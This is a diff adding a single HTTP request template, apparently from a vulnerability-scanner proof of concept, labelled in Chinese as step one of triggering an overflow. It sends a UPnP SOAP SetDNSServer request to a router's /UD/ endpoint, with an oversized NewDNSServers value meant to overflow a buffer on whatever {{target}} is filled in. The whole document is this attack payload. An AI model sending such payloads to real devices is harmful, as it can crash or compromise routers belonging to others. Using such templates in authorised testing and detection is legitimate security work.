@@ -1,0 +1,9 @@
+[Step 1 触发溢出]
+POST /UD/ HTTP/1.1
+Host: {{target}}
+Content-Type: text/xml
+SOAPAction: "urn:schemas-upnp-org:service:WANPPPConnection:1#SetDNSServer"
+Content-Length: 412
+Connection: close
+
+<?xml version="1.0"?><SOAP-ENV:Envelope xmlns:SOAP-ENV="http://schemas.xmlsoap.org/soap/envelope/"><SOAP-ENV:Body><u:SetDNSServer xmlns:u="urn:schemas-upnp-org:service:WANPPPConnection:1"><NewDNSServers>99999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999999</NewDNSServers></u:SetDNSServer></SOAP-ENV:Body></SOAP-ENV:Envelope>
